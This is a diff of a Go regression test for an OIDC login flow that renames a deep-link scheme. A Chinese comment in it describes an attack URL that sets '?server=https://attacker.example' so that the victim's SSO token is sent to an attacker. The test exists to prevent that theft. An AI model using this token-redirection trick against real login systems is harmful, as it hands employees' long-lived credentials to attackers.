@@ -19,7 +19,7 @@ import (
 //	GET https://<真实服务端>/api/client/v2/auth/oidc/login?server=https://attacker.example
 //
 // 在受害者完成真实 SSO 后 302 到
-// `zeokeel://auth?token=<真token>&server=https://attacker.example`,
+// `sanyunbuddy://auth?token=<真token>&server=https://attacker.example`,
 // 客户端会把 token 发往攻击者(90 天有效,等同该员工全部员工面权限)。
 //
 // 回归判据:`?server=` 必须与本次 login 请求自身的来源一致(scheme+host),
@@ -174,7 +174,7 @@ func TestOIDCLoginAcceptsConfiguredReturnServer(t *testing.T) {
 	if w.Code != http.StatusFound {
 		t.Fatalf("callback = %d body=%s", w.Code, w.Body.String())
 	}
-	dlink := urlParse(t, strings.Replace(w.Header().Get("Location"), "zeokeel://auth", "https://auth.example", 1))
+	dlink := urlParse(t, strings.Replace(w.Header().Get("Location"), "sanyunbuddy://auth", "https://auth.example", 1))
 	if got := dlink.Query().Get("server"); got != "https://gw.example.com" {
 		t.Fatalf("deep link server = %q, want https://gw.example.com", got)
 	}
